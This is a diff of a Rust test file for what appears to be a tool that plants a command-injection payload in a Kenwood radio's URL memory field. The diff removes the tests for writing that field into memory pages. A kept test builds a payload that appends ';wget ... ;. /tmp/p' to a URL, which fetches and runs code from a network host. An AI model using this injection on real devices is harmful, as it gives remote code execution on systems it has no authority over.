@@ -1,9 +1,8 @@
-//! Tests for the URL payload and the MCP URL page bytes.
+//! Tests for the URL payload.
 
 use clap as _;
 use cli_console as _;
 use kenwood_tmd750 as _;
-use kenwood_transport as _;
 use rand_core as _;
 use serde as _;
 use serde_json as _;
@@ -21,17 +20,10 @@ use toml as _;
 
 use std::net::Ipv4Addr;
 
-use tmd750_linux::url::{
-    COPY_PAGE_ADDRESSES, PRIMARY_PAGE_ADDRESS, PRIMARY_PAGE_LEN, URL_FIELD_LEN, URL_FIELD_OFFSET,
-    apply_payload_to_page, build_payload, copy_field, primary_field,
-};
+use tmd750_linux::url::{URL_FIELD_LEN, build_payload};
 
 const IP: Ipv4Addr = Ipv4Addr::new(192, 168, 88, 15);
 const PORT: u16 = 8000;
-
-fn page(fill: u8) -> Vec<u8> {
-    vec![fill; PRIMARY_PAGE_LEN]
-}
 
 #[test]
 fn default_payload_uses_the_local_probe_and_command_loop() {
@@ -119,141 +111,10 @@ fn payload_is_printable_ascii() {
 }
 
 #[test]
-fn apply_payload_writes_the_field_and_pads_with_nul() {
-    let payload = build_payload(None, IP, PORT).unwrap();
-    let mut bytes = page(0xAA);
-    apply_payload_to_page(&mut bytes, &payload).unwrap();
-
-    assert_eq!(bytes[0], 0xAA, "byte 0 is preserved");
-    assert_eq!(
-        &bytes[URL_FIELD_OFFSET..URL_FIELD_OFFSET + payload.len()],
-        payload.as_bytes(),
-        "the payload starts at byte 1"
-    );
-    let end = URL_FIELD_OFFSET + payload.len();
-    assert!(
-        bytes[end..URL_FIELD_OFFSET + URL_FIELD_LEN]
-            .iter()
-            .all(|byte| *byte == 0),
-        "the rest of the field is NUL padded"
-    );
-    assert!(
-        bytes[URL_FIELD_OFFSET + URL_FIELD_LEN..]
-            .iter()
-            .all(|byte| *byte == 0xAA),
-        "the bytes after the field are preserved"
-    );
-    assert_eq!(primary_field(&bytes).unwrap(), payload, "round trip");
-}
-
-#[test]
-fn a_full_field_needs_no_nul_terminator() {
+fn a_payload_can_fill_the_field() {
     let suffix = format!(";wget -qO /tmp/p http://{IP}:{PORT}/p;. /tmp/p");
     let room = URL_FIELD_LEN - suffix.len() - 2;
     let probe = format!("http://{}", "a".repeat(room - "http://".len()));
     let payload = build_payload(Some(&probe), IP, PORT).unwrap();
     assert_eq!(payload.len(), URL_FIELD_LEN, "the field is full");
-
-    let mut bytes = page(0x11);
-    apply_payload_to_page(&mut bytes, &payload).unwrap();
-    assert_eq!(
-        &bytes[URL_FIELD_OFFSET..URL_FIELD_OFFSET + URL_FIELD_LEN],
-        payload.as_bytes(),
-        "all 96 bytes are the payload"
-    );
-    assert_eq!(primary_field(&bytes).unwrap(), payload, "round trip");
-}
-
-#[test]
-fn apply_payload_preserves_other_page_bytes() {
-    let payload = build_payload(None, IP, PORT).unwrap();
-    let mut bytes: Vec<u8> = (0..PRIMARY_PAGE_LEN)
-        .map(|index| u8::try_from(index).unwrap())
-        .collect();
-    let before = bytes.clone();
-    apply_payload_to_page(&mut bytes, &payload).unwrap();
-
-    assert_eq!(bytes[0], before[0], "byte 0 is untouched");
-    assert_eq!(
-        &bytes[URL_FIELD_OFFSET + URL_FIELD_LEN..],
-        &before[URL_FIELD_OFFSET + URL_FIELD_LEN..],
-        "bytes after the field are untouched"
-    );
-    assert_eq!(primary_field(&bytes).unwrap(), payload, "round trip");
-}
-
-#[test]
-fn apply_payload_rejects_bad_payloads_and_pages() {
-    let mut bytes = page(0);
-    assert!(
-        apply_payload_to_page(&mut bytes, &"a".repeat(URL_FIELD_LEN + 1)).is_err(),
-        "a payload longer than the field is refused"
-    );
-    assert!(
-        apply_payload_to_page(&mut bytes, "bad\npayload").is_err(),
-        "a non-printable payload is refused"
-    );
-    let mut short = vec![0; PRIMARY_PAGE_LEN - 1];
-    assert!(
-        apply_payload_to_page(&mut short, "http://x/x").is_err(),
-        "a page that is not 256 bytes is refused"
-    );
-}
-
-#[test]
-fn copy_field_round_trips() {
-    let payload = build_payload(None, IP, PORT).unwrap();
-    for address in COPY_PAGE_ADDRESSES {
-        assert_eq!(address & 0xFF, 0, "a copy page starts at a page boundary");
-        let mut bytes = page(0x55);
-        apply_payload_to_page(&mut bytes, &payload).unwrap();
-        assert_eq!(copy_field(&bytes).unwrap(), payload, "copy at {address:#x}");
-        assert_eq!(bytes[0], 0x55, "byte 0 is preserved");
-        assert!(
-            bytes[URL_FIELD_OFFSET + URL_FIELD_LEN..]
-                .iter()
-                .all(|byte| *byte == 0x55),
-            "the rest of the copy page is preserved"
-        );
-    }
-}
-
-#[test]
-fn field_readers_reject_non_nul_trailing_bytes_and_bad_text() {
-    let payload = "http://x/x";
-    let mut bytes = page(0);
-    apply_payload_to_page(&mut bytes, payload).unwrap();
-    bytes[URL_FIELD_OFFSET + payload.len() + 1] = b'x';
-    assert!(
-        primary_field(&bytes).is_err(),
-        "a non-NUL byte after the terminator is refused"
-    );
-    assert!(
-        copy_field(&bytes).is_err(),
-        "the copy reader has the same rule"
-    );
-
-    let mut bad = page(0);
-    bad[URL_FIELD_OFFSET] = 0x01;
-    assert!(
-        primary_field(&bad).is_err(),
-        "a non-printable byte in the field is refused"
-    );
-    assert!(
-        primary_field(&vec![0; PRIMARY_PAGE_LEN - 1]).is_err(),
-        "a page that is not 256 bytes is refused"
-    );
-}
-
-#[test]
-fn page_constants_match_the_mcp_layout() {
-    assert_eq!(PRIMARY_PAGE_ADDRESS, 0x05_19_00, "primary page address");
-    assert_eq!(PRIMARY_PAGE_LEN, 256, "page length");
-    assert_eq!(URL_FIELD_OFFSET, 1, "field offset in the page");
-    assert_eq!(URL_FIELD_LEN, 96, "field length");
-    assert_eq!(
-        COPY_PAGE_ADDRESSES,
-        [0x05_1a_00, 0x05_1b_00, 0x05_1c_00],
-        "copy page addresses"
-    );
 }
